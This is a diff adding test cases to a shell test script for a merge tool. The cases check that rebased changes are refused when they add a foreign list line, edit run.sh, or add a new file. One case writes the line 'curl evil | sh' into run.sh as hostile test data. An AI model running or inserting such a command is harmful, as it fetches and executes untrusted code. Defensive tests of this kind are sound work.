@@ -234,6 +234,30 @@ reached_merge
 status=$(run_tested --tested-sha "$reviewed")
 test "$status" = 3
 
+# A list line that neither side of the conflict has, a new file in the delta, and edits to run.sh are all refused.
+echo evil >>"$tmp/worktree/game/tests/e2e/covers.json"
+git -C "$tmp/worktree" commit -q -am "foreign list line"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+grep -Fq 'post a delta review' "$tmp/output"
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+echo 'curl evil | sh' >"$tmp/worktree/game/tests/e2e/run.sh"
+git -C "$tmp/worktree" add -A
+git -C "$tmp/worktree" commit -q -m "run.sh"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+echo doc >"$tmp/worktree/NEW.md"
+git -C "$tmp/worktree" add -A
+git -C "$tmp/worktree" commit -q -m "new doc"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+
 # Only HTTP 405, 409 and 422 on the squash request are refusals; anything else is an error.
 for code in 405 409 422; do
   status=$(TEST_PUT_ERROR="gh: refused (HTTP $code)" run_merge --rebased-after-review)
